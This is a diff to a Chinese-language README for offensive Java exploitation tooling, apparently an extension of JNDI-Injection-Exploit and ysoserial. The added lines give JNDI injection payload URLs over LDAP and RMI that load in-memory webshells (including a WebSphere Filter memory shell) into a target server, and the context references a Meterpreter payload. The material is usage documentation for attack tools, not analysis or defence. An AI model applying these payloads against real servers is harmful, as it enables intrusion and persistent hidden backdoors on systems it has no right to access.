@@ -211,9 +211,13 @@ ldap://127.0.0.1:1389/[Basic or TomcatBypass]/E-Meterpreter/msf/[msf_ip]/[msf_po
 - 命令 `EX-MS-WSFMSFromThread-...`：通过线程类加载器获取指定上下文系统内植入 Websphere Filter 型内存马
 
 + JNDI-Injection-Exploit 用法：
-  + shell后可以加额外参数，需要base64编码
-```java
-ldap://127.0.0.1:1389/[Basic or TomcatBypass]/[E-EX-MS-MemShellClass-...]/shell/base64params
+    + shell后可以加额外参数，需要base64编码，参数具体看1.5
+```
+ldap://127.0.0.1:1389/[Basic or TomcatBypass]/[M-EX-MS-MemShellClass-...]/shell/base64params
+```
+
+```
+rmi://127.0.0.1:1099/M-EX-MS-RFMSFromThreadF-..#params
 ```
 
 + ysoserial
@@ -232,6 +236,10 @@ ldap://127.0.0.1:1389/[Basic or TomcatBypass]/[E-EX-MS-MemShellClass-...]/shell/
 + JNDI-Injection-Exploit 用法：
 ```
 ldap://127.0.0.1:1389/[Basic or TomcatBypass]/[E-EX-MemShellClass]
+```
+
+```
+rmi://127.0.0.1/E-EX-MemShellClass
 ```
 
 + ysoserial
